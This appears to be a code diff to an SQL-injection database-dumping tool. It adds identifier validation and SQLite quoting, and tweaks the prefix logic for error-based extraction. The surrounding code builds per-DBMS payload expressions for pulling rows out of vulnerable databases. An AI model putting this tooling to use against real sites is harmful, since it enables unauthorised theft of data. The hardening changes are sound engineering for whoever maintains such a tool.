@@ -26,6 +26,9 @@ from loguru import logger
 from sqli_scanner import SQLiResult, SQLiScanner
 from blind_dumper import BlindDumper, BlindDumpResult
 
+# H-fix: SQL identifier validation — prevent second-order injection from malicious table/column names
+_SAFE_SQL_IDENT = re.compile(r'^[a-zA-Z0-9_]{1,128}$')
+
 # Shared row categorization — same logic for all injection methods
 try:
     from auto_dumper import categorize_row as _categorize_row_shared
@@ -608,7 +611,10 @@ class SQLiDumper:
         if dbms == "mysql":
             return f"CONCAT(0x{marker_s_hex},{expr},0x{marker_e_hex})"
         elif dbms == "sqlite":
-            return f"'{marker_s}'||({expr})||'{marker_e}'"
+            # SQLite has no CONCAT() — use || concatenation with string literals
+            sqlite_s = "'" + marker_s.replace("'", "''") + "'"
+            sqlite_e = "'" + marker_e.replace("'", "''") + "'"
+            return f"{sqlite_s}||({expr})||{sqlite_e}"
         elif dbms == "mssql":
             # MSSQL: 0x hex literals implicitly convert to varchar
             return f"0x{marker_s_hex}+CAST(({expr}) AS VARCHAR(MAX))+0x{marker_e_hex}"
@@ -621,6 +627,7 @@ class SQLiDumper:
             chr_e = "||".join(f"CHR({ord(c)})" for c in marker_e)
             return f"{chr_s}||({expr})||{chr_e}"
         elif dbms == "db2":
+            # DB2 uses || concatenation with CHR() for special characters
             chr_s = "||".join(f"CHR({ord(c)})" for c in marker_s)
             chr_e = "||".join(f"CHR({ord(c)})" for c in marker_e)
             return f"{chr_s}||({expr})||{chr_e}"
@@ -731,11 +738,9 @@ class SQLiDumper:
         base, params = scanner._parse_url(sqli.url)
         original = params[sqli.parameter][0] if isinstance(params[sqli.parameter], list) else params[sqli.parameter]
         
-        # v5-audit: Use _determine_prefix_suffix (same as union/other methods)
-        # to respect scanner-detected prefix/suffix for parenthesized injections
+        # Use the same prefix/suffix logic as all other methods
         prefix, suffix, _is_replace = self._determine_prefix_suffix(sqli, original)
-        # For error-based we need ' AND ' style, not ' AND 1=2 '
-        # Strip the '1=2' part that _determine_prefix_suffix adds for UNION
+        # For error-based extraction we need AND (not AND 1=2), strip the row-suppression part
         prefix = prefix.replace(' AND 1=2 ', ' AND ').replace(' AND 1=2', ' AND ')
         
         # Build ordered list of techniques to try
@@ -1228,6 +1233,15 @@ class SQLiDumper:
         Returns:
             List of row dictionaries
         """
+        # H-fix: Validate SQL identifiers to prevent second-order injection
+        if not _SAFE_SQL_IDENT.match(table):
+            logger.warning(f"[SQLiDumper] Rejecting unsafe table name: {table!r}")
+            return []
+        columns = [c for c in columns if _SAFE_SQL_IDENT.match(c)]
+        if not columns:
+            logger.warning(f"[SQLiDumper] No safe column names for table {table}")
+            return []
+
         if limit is None:
             limit = self.max_rows
         
